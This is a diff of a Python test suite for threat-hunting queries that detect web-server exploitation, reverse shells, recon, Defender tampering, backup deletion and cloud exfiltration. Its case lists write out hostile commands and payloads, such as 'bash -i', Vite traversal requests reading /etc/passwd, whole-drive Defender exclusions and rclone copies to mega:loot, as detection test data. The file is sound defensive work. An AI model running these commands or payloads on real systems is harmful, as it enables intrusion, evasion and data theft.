+    assert "Scheduled Task" in nemesiis_cql("w3wp.exe", sys32 + r"\cmd.exe", r"cmd /c schtasks /create /tn \Microsoft\Windows\DeviceHealth\D1a2b3c4d5e /tr x")
     assert "MSBuild" in nemesiis_cql("w3wp.exe", net + r"\MSBuild.exe", r"MSBuild.exe C:\ProgramData\DeviceHealth_ab12cd34ef\project.xml")
     assert "Machine Key" in nemesiis_cql("w3wp.exe", sys32 + r"\reg.exe", r"reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0 /s /f AutoGenKeys")
     assert "Scheduled Task" in nemesiis_cql("w3wp.exe", sys32 + r"\schtasks.exe", r"schtasks /create /tn \Microsoft\Windows\DeviceHealth\D1a2b3c4d5e /tr x")
@@ -272,12 +614,19 @@ def test_nemesiis_cql_post_exploitation():
     assert nemesiis_cql("explorer.exe", sys32 + r"\cmd.exe", "cmd.exe") is None
 
 
+def test_web_cql_sorts_keep_single_events():
+    # sort() returns 200 rows by default, so a count-1 row would be cut off
+    for rel in ("cql/execution/nemesiis-w3wp-msbuild-postexploit.cql", "cql/execution/java-appserver-shell-spawn.cql"):
+        _pin(_read(rel), "| sort(ExecCount, order=desc, limit=20000)")
+
+
 # ---------- NemesIIS IIS worker children + webshell writes (KQL, Defender) ----------
 def test_nemesiis_kql_lists():
     kql = _read("kql/initial-access/nemesiis-iis-w3wp-webshell.kql")
     assert kql, "NemesIIS KQL hunt missing"
     children = re.search(r"let SuspiciousChildren = dynamic\(\[(.*?)\]\)", kql, re.S).group(1).lower()
     assert '"msbuild.exe"' in children and '"cmd.exe"' in children and '"whoami.exe"' in children
+    _pin(kql, "let Lookback = 30d;")  # as far back as Defender keeps data
     assert '"vbc.exe"' not in children and '"csc.exe"' not in children  # compilation alone is normal
     page_rx = re.search(r'FileName matches regex @"([^"]+)"\s*\n', kql).group(1)
     assert re.search(page_rx, "shell.aspx") and re.search(page_rx, "x.ASHX") and not re.search(page_rx, "App_Web_1.dll")
@@ -320,6 +669,25 @@ NODE_CASES = [
     ("sh", 'sh -c "bash -i"', "node", "", "Reverse Shell"),
     ("sh", 'sh -c "id -un"', "node", "", None),
     ("cmd.exe", 'cmd /d /s /c "tasklist /FO CSV /NH"', "node.exe", "", None),
+    # command substitution: the command sits between $( and )
+    ("sh", 'sh -c "echo $(whoami)"', "node", "", "Recon"),
+    ("sh", 'sh -c "echo $(hostname)"', "node", "", "Recon"),
+    ("sh", 'sh -c "echo $(/usr/bin/id)"', "node", "", "Recon"),
+    ("sh", 'sh -c "docker run -u $(id -u):$(id -g) app"', "node", "", None),
+    ("sh", """sh -c "psql -c 'select count(id) from t'\"""", "node", "", None),
+    ("sh", 'sh -c "jest -t resolve(hostname)"', "node", "", None),
+    # the same with a redirect, .exe, a Windows path or backticks
+    ("sh", 'sh -c "echo $(whoami 2>/dev/null)"', "node", "", "Recon"),
+    ("sh", 'sh -c "x=$(id 2>&1);echo $x"', "node", "", "Recon"),
+    ("powershell.exe", r'powershell -c "echo $(C:\Windows\System32\whoami.exe)"', "node.exe", "", "Recon"),
+    ("sh", 'sh -c "echo `whoami`"', "node", "", "Recon"),
+    ("sh", 'sh -c "id 2>&1"', "node", "", "Recon"),
+    ("cmd.exe", r"cmd /c whoami>c:\t.txt", "node.exe", "", "Recon"),
+    ("sh", 'sh -c "echo $(id -u 2>/dev/null)"', "node", "", None),
+    ("sh", 'sh -c "HOST=$(hostname -I) vite"', "node", "", None),
+    ("sh", 'sh -c "echo $(hostname-lookup x)"', "node", "", None),
+    ("sh", """sh -c "mysql -e 'select `id` from users'\"""", "node", "", None),
+    ("sh", """sh -c "psql -c 'select 1 from t where id > 5 or id>9'\"""", "node", "", None),
 ]
 
 
@@ -333,6 +701,9 @@ def vite_kql(proc, cmd, parent, grandparent=""):
     assert kql, "Vite KQL hunt missing"
     node, shells, tools = (_kql_list(kql, n) for n in ("NodeProcs", "ShellProcs", "DirectTools"))
     p, pp, gp = proc.lower(), parent.lower(), grandparent.lower()
+    _pin(kql, "| where (InitiatingProcessFileName in~ (NodeProcs) and (FileName in~ (DirectTools) or FileName in~ (ShellProcs)))\n"
+         "    or (InitiatingProcessParentFileName in~ (NodeProcs) and InitiatingProcessFileName in~ (ShellProcs) and FileName in~ (DirectTools))",
+         "| where FileName in~ (DirectTools) or isnotempty(CmdSignal)")
     if not ((pp in node and (p in tools or p in shells)) or (gp in node and pp in shells and p in tools)):
         return None
     labels = re.findall(r'ProcessCommandLine matches regex @"([^"]+)", "([^"]+)"', kql)
@@ -349,6 +720,9 @@ def test_vite_kql_node_followup():
     # grandchild: node -> cmd -> whoami.exe is caught even when cmd's own line is unremarkable
     assert vite_kql("whoami.exe", "whoami /all", "cmd.exe", "node.exe")
     assert vite_kql("whoami.exe", "whoami /all", "cmd.exe", "explorer.exe") is None
+    # Linux hostname and Windows wget.exe count as tools too, but only below node
+    for proc, cmd, shell in (("hostname", "hostname", "sh"), ("wget.exe", "wget.exe -q http://203.0.113.9/a", "cmd.exe")):
+        assert vite_kql(proc, cmd, shell, "node") and vite_kql(proc, cmd, shell, "sshd") is None, proc
 
 
 def cql_label(rel, parent, image, cmd):
@@ -379,11 +753,16 @@ def test_vite_cql_node_followup():
         assert (got is None) if want is None else (got and want in got), (cmd, got, want)
 
 
+def test_vite_cql_sort_keeps_rare_rows():  # sort() returns 200 rows by default and would cut a reverse shell seen once
+    assert "| sort(ExecCount, order=desc, limit=20000)" in _read("cql/execution/vite-node-recon-download.cql")
+
+
 # ---------- Vite CVE-2026-140097: exploit requests in web/proxy logs (SPL) ----------
 def vite_spl(uri, query=""):
     from urllib.parse import unquote
     spl = _read("spl/initial-access/vite-dev-server-exploit-requests.spl")
     assert spl, "Vite SPL hunt missing"
+    _pin(spl, '| eval full=urldecode(uri . "?" . query)')
     full = unquote(f"{uri}?{query}")
     return {n for n, rx in re.findall(r'eval (sig_\w+)=if\(match\(full, "((?:[^"\\]|\\.)*)"\)', spl) if re.search(py(rx), full)}
 
@@ -404,6 +783,30 @@ def test_vite_spl_requests():
         assert not vite_spl(benign, "v=1a2b3c"), benign
 
 
+def test_vite_spl_encoded_delimiters_and_paths():
+    for path in ("/@id/__vite-browser-external:x%3F';import('child_process')//", "/@id/__vite-browser-external:x%23';import('fs')//"):
+        assert "sig_exploit" in vite_spl(path), path
+    for path in ("/@fs/a/.env.production.local", "/@fs/a/.env.production", "/@fs/./etc/passwd", "/@fs/a/../.././etc/passwd", "/@fs/proc/1/environ"):
+        assert "sig_fsread" in vite_spl(path), path
+    for path, query in (("/@id/__vite-optional-peer-dep:postcss-import.css:shop", ""), ("/@id/__vite-browser-external:node:fs", "import&t=1765700000000"),
+                        ("/@fs/home/dev/app/.env.d.ts", "import"), ("/@fs/home/dev/app/proc/1/x.ts", ""), ("/@fs/home/dev/./etc/hosts.ts", "")):
+        assert not vite_spl(path, query), path
+
+
+def test_vite_spl_question_mark_before_dots():
+    for uri, query in (("/@fs/x/proj/?/../../../etc/passwd?import&?raw", ""), ("/@fs/x/proj/", "/../../../etc/passwd?import&?raw"),
+                       ("/@fs/x/proj/", "?/../../../etc/passwd"), ("/@fs/x/proj/%3F/../../../etc/passwd", "import"), ("/@fs/x/proj/%23/../../../etc/passwd", "")):
+        assert "sig_fsread" in vite_spl(uri, query), (uri, query)
+    # a path that is only a query value
+    for query in ("ref=/../etc/hosts", "import&from=../../etc/hosts", "/x&f=../etc/hosts", "t=1", "/docs/etc/hosts"):
+        assert not vite_spl("/@fs/app/a.ts", query), query
+
+
+def test_vite_spl_keeps_rows_without_client():  # stats BY drops rows whose BY field is null
+    spl = _read("spl/initial-access/vite-dev-server-exploit-requests.spl")
+    assert 0 < spl.find('| fillnull value="-" client\n') < spl.index("| stats")
+
+
 def test_no_lookbehind_in_kql_or_cql():
     # Defender KQL uses RE2 (no lookbehind); keep CQL portable too.
     for f in list((ROOT / "kql").rglob("*.kql")) + list((ROOT / "cql").rglob("*.cql")):
@@ -422,7 +825,8 @@ def drupal_spl(path, query="", raw=""):
     """Return the sig_* names the Drupal SPL hunt sets for one request (full) or one log line (_raw)."""
     spl = _read("spl/initial-access/drupal-fail2install-installer-reentry.spl")
     assert spl, "Drupal SPL hunt missing"
-    vals = {"full": f"{path}?{query}", "_raw": raw}
+    full = spl_str(re.search(r"^\| eval full=(.*)$", spl, re.M).group(1), {"uri_path": path, "uri_query": query})
+    vals = {"full": full, "_raw": raw}
     return {n for n, f, rx in re.findall(r'eval (sig_\w+)=if\(match\((\w+), "((?:[^"\\]|\\.)*)"\)', spl)
             if re.search(py(rx), vals[f])}
 
@@ -436,6 +840,63 @@ def test_drupal_spl_installer_requests():
     for benign in ("/core/install.php.bak", "/core/modules/x/install.txt", "/user/login", "/core/misc/drupal.js",
                    "/node/1/install-guide", "/wp-admin/install.php", "/core/INSTALL.txt", "//wp-admin/install.php"):
         assert not drupal_spl(benign, "a=1"), benign
+    for query in ("u=/core/install.php", "u=core/install.php", "u=/index.php/core/install.php", "u=https://site.example/install.php"):
+        assert not drupal_spl("/x", query), query  # installer path only in a query value
+    # an encoded ? belongs to the path and must not end it; a real ? still does
+    for path in ("/a%3F/../core/install.php", "/a%3fb/../index.php/core/install.php", "/core%2Finstall.php", "/core/install.php%3Flangcode=en"):
+        assert "sig_installer" in drupal_spl(path), path
+    for path, query in (("/x", "u=%3F/../core/install.php"), ("/x?u=%3F/../core/install.php", ""), ("/a%3F/../core/install.php.bak", "")):
+        assert not drupal_spl(path, query), (path, query)
+
+
+def drupal_findings(events):
+    """Emulate the burst count and case() labels. events: (path, status, method, client, seconds). Returns one label or None per event."""
+    spl = _read("spl/initial-access/drupal-fail2install-installer-reentry.spl")
+    n = int(re.search(r"bin _time AS win span=(\d+)m", spl).group(1)) * 60
+    burst, name, by = re.search(r"eventstats count\(eval\((.*?)\)\) AS (\w+) BY ([\w, ]+)\n", spl).groups()
+    pre, post = re.findall(r"^\| where (.*)$", spl, re.M)
+    case = re.findall(r'^    (.+), "(\d [^"]+)"\)?,?$', spl[spl.index("eval finding=case("):], re.M)
+    assert len(case) == 6, case
+
+    def ok(cond, r):
+        code, _ = _spl_expr(cond)
+        code = re.sub(r"(r\.get\('\w+'\))!=", r"None is not \1 !=", code)  # null != x is not true in SPL
+        try:
+            return cond == "true()" or bool(eval(code, {"r": r}))  # expression from this repo's own query file
+        except TypeError:  # comparison with a null field is false in SPL
+            return False
+    rows = [dict(full=p + "?", _raw="", status=st, method=m, client=_spl_client(spl, c), target="www", win=t // n) for p, st, m, c, t in events]
+    for r in rows:
+        _spl_eval_flags(spl, r)
+        if spl.index("| fillnull") < spl.index("| eventstats") and r["client"] is None:
+            r["client"] = "-"
+    kept = [r for r in rows if ok(pre, r)]
+    for r in kept:  # eventstats skips rows with a null BY field
+        key = [r[k] for k in by.split(", ")]
+        r[name] = None if None in key else sum(ok(burst, p) for p in kept if [p[k] for k in by.split(", ")] == key)
+    return [next(label for cond, label in case if ok(cond, r)) if ok(pre, r) and ok(post, r) else None for r in rows]
+
+
+def test_drupal_spl_burst_labels():
+    def flood(status, clients, n=10):
+        return [("/node/1", status, "GET", clients[i % len(clients)], i) for i in range(n)]
+    one, inst = ["198.51.100.9"], "/core/install.php"
+    for status in (500, 502, 503, 504):
+        assert drupal_findings(flood(status, one) + [(inst, 200, "GET", one[0], 60)])[-1].startswith("1 "), status
+    assert drupal_findings(flood(500, one) + [(inst, 302, "POST", one[0], 60)])[-1].startswith("1 ")
+    assert drupal_findings(flood(500, one) + [(inst, None, "GET", one[0], 60)])[-1].startswith("1 ")  # a row with no status was not refused
+    assert drupal_findings([(inst, None, "GET", one[0], 60)])[-1].startswith("4 ")
+    # look-alikes: refused installer, slow trickle, rate limiting, other window, other client
+    for ev, want in ((flood(500, one) + [(inst, 403, "GET", one[0], 60)], "4 "),
+                     (flood(503, one) + [(inst, 404, "GET", one[0], 60)], "4 "),
+                     (flood(503, one, 9) + [(inst, 200, "GET", one[0], 60)], "3 "),
+                     (flood(429, one) + [(inst, 200, "GET", one[0], 60)], "3 "),
+                     (flood(500, one) + [(inst, 200, "GET", one[0], 1800)], "3 "),
+                     (flood(500, ["203.0.113.5"]) + [(inst, 302, "POST", one[0], 60)], "2 "),
+                     (flood(500, ["-"]) + [(inst, 200, "GET", "-", 60)], "3 "),
+                     (flood(500, [None]) + [(inst, 200, "GET", None, 60)], "3 ")):  # rows with no client are not one client
+        assert drupal_findings(ev)[-1].startswith(want), (ev[0], ev[-1], drupal_findings(ev)[-1])
+    assert not any(drupal_findings(flood(503, one)))  # a flood without an installer request is no finding
 
 
 def test_drupal_spl_exhaustion_errors():
@@ -492,6 +953,8 @@ def test_drupal_kql_php_drops():
         got = drupal_kql(proc, path, cmd)
         assert (got is None) if want is None else (got and want in got), (proc, path, got, want)
     assert drupal_kql("php-fpm", "/var/www/html/x.php", action="FileDeleted") is None
+    tmp = drupal_kql("php", "/tmp/x.php")
+    assert "Review" in tmp and "docroot" not in tmp, tmp  # no folder test, so the label must not claim one
 
 
 # ---------- Apache Roller CVE-2026-129448: Java app server spawning shells (CQL) ----------
@@ -529,6 +992,24 @@ JAVA_CASES = [
     ("java", "/bin/sh", 'sh -c "bash -i"', "Reverse Shell"),
     ("java.exe", PS, "powershell \u2013enc JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
     ("tomcat8.exe", WIN + "cmd.exe", "cmd /c net user", "Recon"),
+    ("tomcat8.exe", WIN + "cmd.exe", "cmd /c net.exe user", "Recon"),
+    ("java.exe", WIN + "net.exe", "net.exe user /domain", "Recon"),
+    ("java.exe", WIN + "net1.exe", "net1 localgroup administrators", "Recon"),
+    ("java.exe", WIN + "net.exe", r'"C:\Windows\System32\net.exe" user /domain', "Recon"),
+    ("java.exe", WIN + "cmd.exe", r"cmd.exe /c whoami>C:\Windows\Temp\o.txt", "Recon"),
+    ("java", "/bin/sh", 'sh -c "cat /etc/passwd>/tmp/o"', "Recon"),
+    ("java", "/usr/bin/cat", "cat /etc/passwd", "Recon"),
+    ("java", "/usr/bin/pwsh", "pwsh --enc JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
+    ("java.exe", WIN + "cmd.exe", "cmd.exe /c powershell ^-enc JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
+    ("java.exe", PS, "powershell -en JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
+    ("java.exe", PS, 'powershell.exe "-enc" aABlAGwAbABvACAAdwBvAHIAbABkAA==', "Encoded PowerShell"),
+    ("java.exe", PS, "powershell.exe '-EncodedCommand' aABlAGwAbABvACAAdwBvAHIAbABkAA==", "Encoded PowerShell"),
+    ("java", "/bin/sh", 'sh -c "cd /tmp;id>/tmp/o"', "Recon"),
+    ("java", "/bin/sh", 'sh -c "cd /tmp && id 2>&1"', "Recon"),
+    ("java", "/bin/sh", 'sh -c "id>/tmp/o;ls"', "Recon"),
+    ("java", "/bin/sh", 'sh -c "echo a|id>>~/x"', "Recon"),
+    ("java", "/bin/sh", "sh -c \"cd /tmp;id>'/tmp/o'\"", "Recon"),
+    ("java", "/bin/sh", "sh -c 'id > /tmp/o && cat /tmp/o'", "Recon"),
     # benign app-server / build activity: must NOT match
     ("java", "/bin/sh", "/bin/sh /opt/tomcat/bin/catalina.sh stop", None),
     ("java", "/bin/sh", "/bin/sh /opt/tomcat/bin/startup.sh", None),
@@ -552,6 +1033,29 @@ JAVA_CASES = [
     ("java", "/bin/bash", "bash -c /opt/app/bin/run.sh -i 30", None),
     ("java", "/bin/bash", 'bash -c "groups jenkins"', None),
     ("java.exe", PS, r"powershell -ExecutionPolicy Bypass -File C:\build\deploy.ps1", None),
+    ("java", "/usr/bin/cat", "cat /etc/os-release", None),
+    ("java", "/usr/bin/cat", "cat /proc/meminfo", None),
+    ("java.exe", WIN + "net.exe", r"net.exe use Z: \\files01\share", None),
+    ("java.exe", WIN + "net.exe", r'"C:\Windows\System32\net.exe" use Z: \\files01\share /user:corp\svc', None),
+    ("java", "/usr/bin/pwsh", "pwsh /opt/build/sync.ps1 /var/www/site/en /var/www/backup/site/english", None),  # a folder, not a switch
+    ("java.exe", WIN + "cmd.exe", "cmd /c net.exe start Spooler", None),
+    ("java.exe", WIN + "cmd.exe", "cmd /c dotnet.exe user-secrets list", None),
+    ("java.exe", WIN + "ipconfig.exe", "ipconfig /all", None),  # Java libraries read the MAC address this way
+    ("java", "/usr/bin/uname", "uname -a", None),
+    ("java", "/bin/sh", 'sh -c "cd /tmp; id -u"', None),  # id with switches is normal in Java libraries (known gap)
+    ("java.exe", PS, "powershell -File C:/deploy/deploy.ps1 -en prod", None),
+    ("java.exe", PS, 'powershell -File C:/deploy/deploy.ps1 "-en" prod', None),
+    ("java", "/usr/bin/pwsh", 'pwsh /opt/build/sync.ps1 "/var/www/site/en" /var/www/backup/site/english', None),
+    ("java", "/bin/sh", 'sh -c "hostname > /tmp/host"', None),
+    ("java", "/bin/sh", 'sh -c "id 2>&1"', None),
+    # SQL, not a redirect
+    ("java", "/bin/sh", "sh -c \"mysql -e 'select 1 from t where id>5; select 2'\"", None),
+    ("java", "/bin/sh", "sh -c \"mysqldump --where='id>100' db | gzip\"", None),
+    ("java", "/bin/sh", "sh -c \"mysqldump --where='a=1 && id > 100' db\"", None),
+    ("java", "/bin/sh", "sh -c \"psql -c 'select * from t where a || id > b'\"", None),
+    ("java", "/bin/sh", "sh -c \"grep 'a|id>' f.xml\"", None),
+    ("java", "/bin/sh", 'sh -c "sed s/<b;id>x/ f"', None),
+    ("java", "/bin/sh", "sh -c \"grep -c 'id>' pom.xml | cat\"", None),
     ("explorer.exe", WIN + "cmd.exe", "cmd /c whoami", None),
     ("node", "/bin/sh", 'sh -c "curl http://203.0.113.9/x"', None),
 ]
@@ -598,21 +1102,23 @@ def test_teamcity_spl_agent_requests():
     for uri, ip in (("/app/agents/v1/agents/register", "198.51.100.7"), ("/app/agents", "198.51.100.7"),
                     ("https://tc.example.com/app/agents/v1/commands/next", "203.0.113.5"), ("/APP/AGENTS/v1/x", "203.0.113.6"),
                     ("/app/agents;jsessionid=x/v1/register", "198.51.100.7"), ("//app/agents/v1/register", "198.51.100.7"),
-                    ("/app//agents/v1/register", "198.51.100.7")):
+                    ("/app//agents/v1/register", "198.51.100.7"), ("/teamcity/app/agents", "198.51.100.7"),
+                    ("https://ci.example.com/TeamCity/app/agents/v1/register", "198.51.100.7")):
         label, _ = teamcity_spl(uri=uri, client=ip)
         assert label and "known" in label.lower(), (uri, label)
     for uri, ip in (("/app/agents/v1/commands/next", "10.0.0.11"), ("/app/agents/v1/agents/register", "10.20.30.44"),
-                    ("/app/rest/agents", "198.51.100.7"), ("/app/agentsfoo", "198.51.100.7"), ("/login.html", "198.51.100.7")):
+                    ("/app/rest/agents", "198.51.100.7"), ("/app/agentsfoo", "198.51.100.7"), ("/login.html", "198.51.100.7"),
+                    ("/teamcity/app/rest/agents", "198.51.100.7"), ("/docs/app/agents", "198.51.100.7")):
         assert teamcity_spl(uri=uri, client=ip)[0] is None, (uri, ip)
 
 
 def test_spl_correlations_are_windowed_and_null_safe():
-    # eventstats BY skips rows whose BY fields are null, so fillnull must come first;
+    # rows with no client must not be pooled as one "-" client, so fillnull comes after eventstats but before stats;
     # whole-window per-client correlation joins unrelated requests days apart.
     drupal = _read("spl/initial-access/drupal-fail2install-installer-reentry.spl")
-    assert drupal.index("| fillnull") < drupal.index("| eventstats")
+    assert drupal.index("| eventstats") < drupal.index("| fillnull") < drupal.index("| stats")
     nemesiis = _read("spl/initial-access/nemesiis-iis-exploit-requests.spl")
-    assert re.search(r"bin _time AS win span=\w+", nemesiis) and re.search(r"eventstats .* BY client, win", nemesiis)
+    assert re.search(r"bin _time AS win span=\w+", nemesiis) and re.search(r"eventstats .* BY host, client, win\n", nemesiis)
 
 
 def test_drupal_kql_has_device_allowlist():
@@ -670,6 +1176,10 @@ RECOVERY_CASES = [  # (FileName, ProcessCommandLine, InitiatingProcessFileName, 
     ("bcdedit.exe", "bcdedit /set {default} bootstatuspolicy DisplayAllFailures", "cmd.exe", None),
     ("powershell.exe", 'powershell.exe -NoProfile -Command "$t = New-WBBackupTarget -VolumePath E:; Remove-WBBackupSet -BackupTarget $t -KeepVersions 7 -Force"', "taskeng.exe", None),  # retention job
     ("powershell.exe", 'powershell -c "Remove-WBBackupSet -KeepVersions 0 -Force"', "cmd.exe", "Backup Deletion"),
+    # a retention job in the same line must not hide a catalog deletion
+    ("powershell.exe", 'powershell -c "Remove-WBBackupSet -KeepVersions 1; Remove-WBCatalog"', "cmd.exe", "Backup Deletion"),
+    ("cmd.exe", "cmd /c wbadmin delete backup -keepVersions:1 & wbadmin delete catalog -quiet", "evil.exe", "Backup Deletion"),
+    ("powershell.exe", 'powershell -c "Remove-WBBackupSet -KeepVersions 1; Get-WBSummary"', "taskeng.exe", None),
 ]
 
 
@@ -681,8 +1191,10 @@ def recovery_kql(proc, cmd, parent):
     labels = re.findall(r'ProcessCommandLine matches regex @"([^"]+)", "([^"]+)"', kql)
     assert labels, "no case() labels parsed"
     label = next((label for rx_, label in labels if re.search(rx_, cmd)), None)
-    for sig, rx_ in re.findall(r'where not\(Signal == "([^"]+)" and ProcessCommandLine matches regex @"([^"]+)"\)', kql):
-        if label == sig and re.search(rx_, cmd):
+    drops = re.findall(r'where not\(Signal == "([^"]+)" and ProcessCommandLine matches regex @"([^"]+)"(?: and not\(ProcessCommandLine matches regex @"([^"]+)"\))?\)', kql)
+    assert drops, "retention exclusion not parsed"
+    for sig, rx_, unless in drops:
+        if label == sig and re.search(rx_, cmd) and not (unless and re.search(unless, cmd)):
             return None
     return label
 
@@ -807,6 +1319,28 @@ DEFENDER_CASES = [  # (image, CommandLine, expected label substring or None)
     (PS, 'powershell.exe -c "sc.exe config WinDefend start= auto; sc.exe config DiagTrack start= disabled"', None),
     (PS, "powershell.exe -ExecutionPolicy Bypass -Command \"Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' -Name DisableAntiSpyware -Value 0 -Type DWord; if ((Get-ItemProperty 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender').DisableAntiSpyware -eq 1) { exit 1 } else { exit 0 }\"", None),
     (PS, "powershell New-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' -Name DisableAntiSpyware -Value 1 -PropertyType DWord -Force", "Policy Registry"),
+    # whole-drive exclusions: wildcard, end of statement, closing quotes and brackets
+    (PS, r"powershell Add-MpPreference -ExclusionPath C:\*", "Broad or User-Writable Exclusion"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath C:\; Start-Sleep 1", "Broad or User-Writable Exclusion"),
+    (PS, "powershell -c \"Add-MpPreference -ExclusionPath 'C:\\'\"", "Broad or User-Writable Exclusion"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath @('C:\')", "Broad or User-Writable Exclusion"),
+    (PS, r'powershell -c "& {Add-MpPreference -ExclusionPath C:\}"', "Broad or User-Writable Exclusion"),
+    (PS, r'powershell -c "Add-MpPreference -ExclusionPath \"C:\\\""', "Broad or User-Writable Exclusion"),
+    (PS, r'powershell -c "Add-MpPreference -ExclusionPath \"C:\*\""', "Broad or User-Writable Exclusion"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath C:\*.*", "Broad or User-Writable Exclusion"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath C:/", "Broad or User-Writable Exclusion"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath $env:SystemDrive\ -Force", "Broad or User-Writable Exclusion"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath $env:SystemDrive\Builds", "Defender Exclusion Added"),
+    # forward slashes, and the ${env:NAME} form
+    *[(PS, "powershell Add-MpPreference -ExclusionPath " + p, "Broad or User-Writable Exclusion") for p in (
+        "C:/Users/Public", "'C:/ProgramData/x'", r"C:\Users/bob", "${env:TEMP}", r'"${env:ProgramData}\x"', "${env:SystemDrive}", r"${env:SystemDrive}\ -Force", "${env:SystemDrive}/")],
+    (PS, 'powershell -c "& {Add-MpPreference -ExclusionPath $env:SystemDrive}"', "Broad or User-Writable Exclusion"),
+    *[(PS, "powershell Add-MpPreference -ExclusionPath " + p, "Defender Exclusion Added") for p in (
+        "D:/Builds/agent", r"${env:SystemDrive}\Builds", "${env:SystemDrive}/Builds", r"${env:ProgramFiles}\App", "D:/UserData/x")],
+    (PS, r"powershell try { Add-MpPreference -ExclusionPath D:\Builds } catch { 'Error:' }", "Defender Exclusion Added"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath D:\Builds\*", "Defender Exclusion Added"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath D:\Builds\; Set-Location C:\*", "Defender Exclusion Added"),
+    (PS, r"powershell Add-MpPreference -ExclusionPath C:\*.log", "Defender Exclusion Added"),
 ]
 
 
@@ -814,6 +1348,8 @@ def test_defender_tampering_cql():
     for image, cmd, want in DEFENDER_CASES:
         got = cql_label("cql/defense-evasion/defender-tampering.cql", "explorer.exe", image, cmd)
         assert (got is None) if want is None else (got and want in got), (cmd, got, want)
+    # sort() keeps 200 rows by default, which would cut the rare rows
+    assert "| sort(ExecCount, order=desc, limit=20000)" in _read("cql/defense-evasion/defender-tampering.cql")
 
 
 
@@ -1177,6 +1713,20 @@ ARCHIVE_CASES = [  # (FileName, ProcessCommandLine, InitiatingProcessFileName, P
     ("7z.exe", r"7z.exe a D:\x\o.7z D:\src\users\controllers", "cmd.exe", "7z.exe", None, None),
     ("7z.exe", r"7z.exe a -tzip C:\agent\_work\1\a\users-svc.zip C:\agent\_work\1\s\users\*", "cmd.exe", "7z.exe", None, None),
     ("7z.exe", r"7z.exe a D:\x\o.7z C:\x\Users\Controllers", "cmd.exe", "7z.exe", None, None),
+    # tar mode without a dash: the archive on a NAS is output, a share source still counts
+    ("tar.exe", r"tar.exe cf \\nas01\bk\logs.tar C:\logs", "cmd.exe", "bsdtar", None, None),
+    ("tar.exe", r'"C:\Windows\System32\tar.exe" cfv \\nas01\bk\logs.tar C:\logs', "cmd.exe", "bsdtar", None, None),
+    ("tar.exe", r"tar.exe cf D:\o.tar \\fs01\hr", "cmd.exe", "bsdtar", MASS, "high"),
+    ("tar.exe", r"tar.exe -czf D:\o.tgz shelf \\fs01\hr", "cmd.exe", "bsdtar", MASS, "high"),  # a member name ending in f is not a mode
+    # only the output is cut out: an archiver started from a share keeps the share label, with or without the dash
+    ("tar.exe", r"\\tsclient\c\tar.exe cf D:\x.tar D:\src", "cmd.exe", "bsdtar", MASS, "high"),
+    ("tar.exe", r'"\\tsclient\c\my tools\tar.exe" cf D:\x.tar D:\src', "cmd.exe", "bsdtar", MASS, "high"),
+    ("tar.exe", r"\\tsclient\c\tar.exe -cf D:\x.tar D:\src", "cmd.exe", "bsdtar", MASS, "high"),
+    ("tar.exe", r"C:\Users\bob\Desktop\tar.exe cf \\nas01\b\x.tar D:\src", "cmd.exe", "bsdtar", None, None),
+    # the long option --file names the output too
+    ("tar.exe", r"tar --create --file=\\nas01\bk\logs.tar C:\logs", "cmd.exe", "bsdtar", None, None),
+    ("tar.exe", r"tar -c --file \\nas01\bk\logs.tar C:\logs", "cmd.exe", "bsdtar", None, None),
+    ("tar.exe", r"tar --create --file=D:\o.tar \\fs01\hr", "cmd.exe", "bsdtar", MASS, "high"),
 ]
 
 
@@ -1194,7 +1744,7 @@ def archive_kql(image, cmd, parent, orig, desc=""):
     _pin(kql,  # the rules below are copied by hand
         'Args = replace_regex(ProcessCommandLine, ImageTokenRx, "")',
         'Out = replace_regex(case(SevenRar, replace_regex(ProcessCommandLine, ArchiveTokenRx, @"\\1"),',
-        'Img in~ ("tar.exe", "bsdtar"), replace_regex(ProcessCommandLine, TarFileArgRx, " "), ProcessCommandLine), OutputArgRx, " ")',
+        'Img in~ ("tar.exe", "bsdtar"), replace_regex(ProcessCommandLine, TarFileArgRx, @"\\1 "), ProcessCommandLine), OutputArgRx, " ")',
         'Src = replace_regex(Out, DirArgRx, " ")',
         "Pwd = SevenRar and ProcessCommandLine matches regex PasswordRx",
         "Share = Out matches regex ShareRx",
@@ -1218,7 +1768,7 @@ def archive_kql(image, cmd, parent, orig, desc=""):
         return None, None
     out = re.sub(rx["ArchiveTokenRx"], r"\1", cmd) if sr else cmd
     if not sr and img in gate("TarCreateRx"):
-        out = re.sub(rx["TarFileArgRx"], " ", out)
+        out = re.sub(rx["TarFileArgRx"], r"\1 ", out)
     out = re.sub(rx["OutputArgRx"], " ", out)
     src = re.sub(rx["DirArgRx"], " ", out)
     flags = {
@@ -1439,6 +1989,25 @@ CLOUD_EXFIL_CASES = [  # (ImageFileName, CommandLine, ParentBaseFileName, GrandP
     (r"C:\Tools\u.exe", r"C:\Tools\u.exe copy D:\x gd:loot --drive-acknowledge-abuse", "cmd.exe", "", "rclone (Staging Path or Renamed)"),
     (WIN + r"\Tools\rclone.exe", "rclone.exe copy corp-backup:hr mega:loot --transfers 8", "cmd.exe", "", "rclone"),
     ("/usr/bin/restic", "restic -r gs:bkt:/ backup /srv", "bash", "", "restic"),
+    # a sanctioned name that is only an option value, or an approved file name in another folder, is not approved
+    (WIN + r"\Tools\rclone.exe", r"rclone.exe copy E:\finance mega:q4 --log-file corp-backup:x", "cmd.exe", "", "rclone"),
+    (WIN + r"\Tools\rclone.exe", r'rclone.exe copy E:\finance mega:q4 --log-file="corp-backup:x"', "cmd.exe", "", "rclone"),
+    (WIN + r"\Tools\rclone.exe", r"rclone.exe copy E:\finance mega:q4 --log-file corp-backup:x -P", "cmd.exe", "", "rclone"),
